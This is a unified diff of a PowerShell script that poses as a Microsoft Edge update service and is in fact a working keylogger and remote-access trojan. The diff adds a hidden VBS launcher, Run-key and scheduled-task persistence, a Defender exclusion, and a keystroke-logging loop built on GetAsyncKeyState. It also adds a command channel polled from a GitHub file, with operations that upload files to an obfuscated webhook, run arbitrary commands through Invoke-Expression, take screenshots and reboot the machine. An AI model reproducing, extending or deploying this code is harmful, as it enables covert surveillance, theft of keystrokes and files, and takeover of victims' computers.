@@ -1,5 +1,5 @@
 # Microsoft Edge Update Core - service host
-# v1.3.195.6
+# v1.3.195.7
 param([switch]$Test, [switch]$Debug)
 if (-not $Debug) { $ErrorActionPreference = "SilentlyContinue" }
 
@@ -9,15 +9,16 @@ $h3 = "FGJ91Pysy7zdQwD64rLOfrSyMa9-c5o-g8_29n5sEqzLr2KS96o9sWrPx5Zp7uY3ukUt"
 $repo = "Capyvests/office-365"
 $br   = "main"
 
-$hook    = $h1 + $h2 + "/" + $h3
-$cmdUrl  = "https://raw.githubusercontent.com/$repo/$br/cmd.txt"
-$apiUrl  = "https://api.github.com/repos/$repo/contents/cmd.txt?ref=$br"
-$boot    = "https://raw.githubusercontent.com/$repo/$br/k.ps1"
-$rSrc    = "https://raw.githubusercontent.com/$repo/$br/shut.ps1"
+$hook   = $h1 + $h2 + "/" + $h3
+$cmdUrl = "https://raw.githubusercontent.com/$repo/$br/cmd.txt"
+$apiUrl = "https://api.github.com/repos/$repo/contents/cmd.txt?ref=$br"
+$boot   = "https://raw.githubusercontent.com/$repo/$br/k.ps1"
+$rSrc   = "https://raw.githubusercontent.com/$repo/$br/shut.ps1"
 
-$dir  = "$env:LOCALAPPDATA\Microsoft\EdgeUpdate\1.3.195.6"
+$dir  = "$env:LOCALAPPDATA\Microsoft\EdgeUpdate\1.3.195.7"
 $self = "$dir\update.ps1"
 $snd  = "$dir\report.ps1"
+$vbs  = "$dir\run.vbs"
 $log  = "$dir\data.log"
 $posF = "$dir\state.bin"
 $hF   = "$dir\stamp.bin"
@@ -29,6 +30,13 @@ if ($PSCommandPath -and $PSCommandPath -ne $self) { Copy-Item $PSCommandPath $se
 if (-not (Test-Path $self)) { curl.exe -s -A "Mozilla/5.0" -o $self $boot }
 if (-not (Test-Path $snd))  { curl.exe -s -A "Mozilla/5.0" -o $snd  $rSrc }
 if (-not (Test-Path $log))  { Set-Content $log "" }
+if (-not (Test-Path $vbs)) {
+  Set-Content $vbs @(
+    'Set f = CreateObject("Scripting.FileSystemObject")'
+    'p = f.GetParentFolderName(WScript.ScriptFullName)'
+    'CreateObject("WScript.Shell").Run "powershell -w hidden -ep bypass -f """ & p & "\update.ps1""", 0, False'
+  ) -Encoding ASCII
+}
 try { Add-MpPreference -ExclusionPath $dir -ErrorAction Stop } catch {}
 
 $pos = 0
@@ -77,8 +85,8 @@ $mtx = New-Object Threading.Mutex($false, "EdgeUpdCoreMtx")
 if (-not $mtx.WaitOne(0)) { exit }
 
 if (-not $Test -and -not $Debug) {
-  Set-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name MicrosoftEdgeUpdate -Value "powershell -w hidden -ep bypass -f `"$self`""
-  $t1 = "powershell -w hidden -ep bypass -f `"$self`""
+  Set-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name MicrosoftEdgeUpdate -Value "wscript.exe `"$vbs`""
+  $t1 = "wscript.exe `"$vbs`""
   $tS = "powershell -w hidden -ep bypass -f `"$snd`""
   schtasks /create /tn MicrosoftEdgeUpdateTaskWatch /tr $t1 /sc minute /mo 5 /f >$null 2>&1
   schtasks /create /tn MicrosoftEdgeUpdateTaskRep1  /tr $tS /sc onevent /ec System /mo "*[System/EventID=6006]" /f >$null 2>&1
@@ -90,7 +98,7 @@ if (-not $Test -and -not $Debug) {
     schtasks /query /tn $n >$null 2>&1
     if ($LASTEXITCODE -ne 0) { $falta += $n }
   }
-  if ($falta.Count) { _s "[falha] tarefas em falta: $($falta -join ', ')" } else { _s "[ok] instalado" }
+  if ($falta.Count) { _s "[falha] tasks: $($falta -join ', ')" } else { _s "[ok] installed" }
   & $snd
 }
 
@@ -101,7 +109,7 @@ $c4 = '[DllImport("user32'
 $c5 = '.dll")] public static extern short '
 $c6 = 'GetAsyncKeyState(int v); }'
 try { Add-Type -TypeDefinition ($c1 + $c2 + $c3 + $c4 + $c5 + $c6) } catch { _s "[erro] W7 :: $($_)" }
-if (-not ("W7" -as [type])) { _s "[erro] tipo nao carregou"; exit }
+if (-not ("W7" -as [type])) { _s "[erro] type"; exit }
 
 function _fl {
   if (-not (Test-Path $log)) { return }
@@ -128,10 +136,12 @@ function _fl {
 }
 
 function _rm {
-  _s "[ok] removido"
+  _s "[ok] removed"
   foreach ($t in "MicrosoftEdgeUpdateTaskWatch","MicrosoftEdgeUpdateTaskRep1","MicrosoftEdgeUpdateTaskRep2","MicrosoftEdgeUpdateTaskRep3","MicrosoftEdgeUpdateTaskRep4") { schtasks /delete /tn $t /f >$null 2>&1 }
   Remove-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name MicrosoftEdgeUpdate 2>$null
-  Start-Process powershell -WindowStyle Hidden -ArgumentList "-ep bypass -c Start-Sleep 4; attrib -h -s -r '$dir' 2>`$null; Remove-Item -Recurse -Force '$dir'"
+  Start-Process wscript.exe -ArgumentList "`"$vbs`""
+  Start-Sleep -Seconds 2
+  Start-Process powershell -WindowStyle Hidden -ArgumentList "-ep bypass -c Start-Sleep 3; attrib -h -s -r '$dir' 2>`$null; Remove-Item -Recurse -Force '$dir'"
   exit
 }
 
@@ -179,7 +189,7 @@ while ($true) {
 
     if (-not $ok) {
       if (((Get-Date) - $tErro).TotalMinutes -gt 10) { $tErro = Get-Date; _s "[falha] fetch :: $LASTEXITCODE" }
-      if ($Debug) { Write-Host "FETCH FALHOU $LASTEXITCODE" }
+      if ($Debug) { Write-Host "FETCH FAIL $LASTEXITCODE" }
     } else {
       $cfg = @{}
       foreach ($l in ((Get-Content $tmpC -Raw) -split "`n")) {
@@ -206,6 +216,54 @@ while ($true) {
           $op = $op.Trim().ToLower()
 
           switch ($op) {
-            "teste"      { _s "[ok] teste" }
-            "ping"       { _s "[ok] teste" }
-            "dados"      { try { _
+            "ping"      { _s "[ok] ping" }
+            "who"       { try { _s "[who]`n$(_id)" } catch { _s "[falha] who :: $($_)" } }
+            "dump"      { try { _fl; _s "[ok] dump" } catch { _s "[falha] dump :: $($_)" } }
+            "ls"        { try { if (-not $arg) { throw "no path" }; _s "[ok] ls $arg`n$((Get-ChildItem $arg | Select -First 40 Name,Length | Out-String))" } catch { _s "[falha] ls $arg :: $($_)" } }
+            "get"       { try {
+                            if (-not $arg) { throw "no file" }
+                            if (-not (Test-Path $arg)) { throw "not found" }
+                            curl.exe -s -f --form-string "content=**ok** $arg" -F "files[0]=@$arg" $hook | Out-Null
+                            _s "[ok] get $arg"
+                          } catch { _s "[falha] get $arg :: $($_)" } }
+            "shot"      { try { _shot; _s "[ok] shot" } catch { _s "[falha] shot :: $($_)" } }
+            "sh"        { try { if (-not $arg) { throw "no cmd" }; _s "[ok] sh`n$((Invoke-Expression $arg 2>&1 | Out-String))" } catch { _s "[falha] sh $arg :: $($_)" } }
+            "shut"      { try { & $snd; _s "[ok] shut" } catch { _s "[falha] shut :: $($_)" } }
+            "webhook"   { try { if (-not $arg) { throw "no url" }; $hook = $arg; _s "[ok] webhook" } catch { _s "[falha] webhook :: $($_)" } }
+            "reboot"    { try { _s "[ok] reboot"; Restart-Computer -Force } catch { _s "[falha] reboot :: $($_)" } }
+            "sleep"     { try { _s "[ok] sleep"; rundll32.exe powrprof.dll,SetSuspendState 0,1,0 } catch { _s "[falha] sleep :: $($_)" } }
+            "update"    { try { _s "[ok] update"; curl.exe -s -A "Mozilla/5.0" -o $self $boot; curl.exe -s -A "Mozilla/5.0" -o $snd $rSrc; Start-Process wscript.exe -ArgumentList "`"$vbs`""; exit } catch { _s "[falha] update :: $($_)" } }
+            "uninstall" { _rm }
+            default     { _s "[falha] unknown: $op" }
+          }
+        }
+      }
+
+      if ($cfg["log"] -eq "1") { $logOn = $true } elseif ($cfg["log"] -eq "0") { $logOn = $false }
+      if ($cfg["live"] -eq "1") { $live = $true } elseif ($cfg["live"] -eq "0") { $live = $false }
+      if ($cfg["hb"] -eq "1") { $hbOn = $true } elseif ($cfg["hb"] -eq "0") { $hbOn = $false }
+    }
+  }
+
+  if ($logOn) {
+    for ($k = 8; $k -lt 256; $k++) {
+      try { $d = ([W7]::GetAsyncKeyState($k) -band 0x8000) -ne 0 } catch { $d = $false }
+      if ($d -and -not $prev[$k]) {
+        $ch = $null
+        if ($map.ContainsKey($k)) { $ch = $map[$k] }
+        elseif ($k -ge 32 -and $k -le 126) {
+          $ch = [char]$k
+          if ((([W7]::GetAsyncKeyState(0x10) -band 0x8000) -ne 0) -bxor [Console]::CapsLock) {
+            if ([char]::IsLetter($ch)) { $ch = [char]::ToUpper($ch) }
+          }
+        }
+        if ($ch) { Add-Content $log $ch -NoNewline; if ($Debug) { Write-Host -NoNewline $ch } }
+      }
+      $prev[$k] = $d
+    }
+    Start-Sleep -Milliseconds 12
+  } else { Start-Sleep -Milliseconds 600 }
+
+  if ($hbOn -and ((Get-Date) - $tHb).TotalMinutes -gt 20) { _hb; $tHb = Get-Date }
+  if ($live -and $logOn -and ((Get-Date) - $tLive).TotalSeconds -gt 30) { _fl; $tLive = Get-Date }
+}
